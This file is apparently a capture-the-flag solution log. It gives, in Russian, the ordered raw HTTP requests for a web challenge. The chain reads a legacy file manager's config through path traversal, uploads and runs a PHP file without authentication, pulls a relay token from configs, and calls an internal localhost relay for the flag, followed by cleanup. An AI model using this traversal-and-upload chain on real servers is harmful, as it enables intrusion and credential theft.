@@ -1,0 +1,66 @@
+### Web «Вложение» — сырые запросы цепочки (порядок = порядок выполнения)
+### Все запросы — только к 89.108.127.99:8094, последовательно, пауза 0,26 с (≤4 запроса/сек)
+
+# 1. карта: где легаси-менеджер
+GET / HTTP/1.1
+Host: 89.108.127.99:8094
+
+GET /assets/js/portal-core.js HTTP/1.1
+Host: 89.108.127.99:8094
+# -> filebrowserUploadUrl: '/js/filemanager/connectors/php/filemanager.php'
+
+# 2. конфиг менеджера через обход пути в download
+GET /js/filemanager/connectors/php/filemanager.php?mode=download&path=%2Fjs%2Ffilemanager%2Fuploads%2F..%2F..%2F..%2Fjs%2Ffilemanager%2Ffilemanager.config.php HTTP/1.1
+Host: 89.108.127.99:8094
+# -> $upload = true; $imagesonly = false; function auth(): bool { return true; }
+
+# 3. загрузка PHP без какой-либо аутентификации
+POST /js/filemanager/connectors/php/filemanager.php HTTP/1.1
+Host: 89.108.127.99:8094
+Content-Type: multipart/form-data; boundary=----q
+
+------q
+Content-Disposition: form-data; name="mode"
+
+add
+------q
+Content-Disposition: form-data; name="currentpath"
+
+/js/filemanager/uploads/
+------q
+Content-Disposition: form-data; name="newfile"; filename="latis-recon-7413.php"
+Content-Type: application/x-php
+
+<?php /* чтение конфигов приложения */ ?>
+------q--
+
+# 4. исполнение
+GET /js/filemanager/uploads/latis-recon-7413.php HTTP/1.1
+Host: 89.108.127.99:8094
+# -> www-data, docroot /srv/www/public, open_basedir и disable_functions пусты
+# -> /srv/www/config/ProjectConfiguration.class.php:
+#      RELAY_ENDPOINT = http://127.0.0.1:9091/v1/clearing/seal
+#      RELAY_HEADER   = X-Latis-Relay
+#      RELAY_OPERATION= issue_attestation
+# -> /srv/www/config/clearing-relay.json: relay_token = latis-ops-26-10-fa72dd90-a861-4f2e-9ad9-f726b3b1c26a
+
+# 5. обращение к внутреннему релию С САМОЙ МАШИНЫ (слушает только 127.0.0.1)
+POST /v1/clearing/seal HTTP/1.1
+Host: 127.0.0.1:9091
+Content-Type: application/json
+X-Latis-Relay: latis-ops-26-10-fa72dd90-a861-4f2e-9ad9-f726b3b1c26a
+
+{"cycle_id":"LTS-2610-047","operation":"issue_attestation"}
+
+# HTTP/1.1 200 OK
+# {"cycle_id":"LTS-2610-047","result":"attestation_issued","control_marker":"CTF365{...}"}
+
+# варианты заголовка, проверенные в том же запросе:
+#   X-Latis-Relay: <relay_token>            -> 200, флаг
+#   X-Latis-Relay: <bridge_id>              -> 403 {"error":"invalid_relay_identity"}
+#   X-Latis-Relay: <token> + Bearer <token> -> 200, флаг
+
+# 6. очистка
+GET /js/filemanager/uploads/latis-clean-7413.php HTTP/1.1
+Host: 89.108.127.99:8094
+# -> все latis-*-7413.php удалены, чужие файлы не тронуты
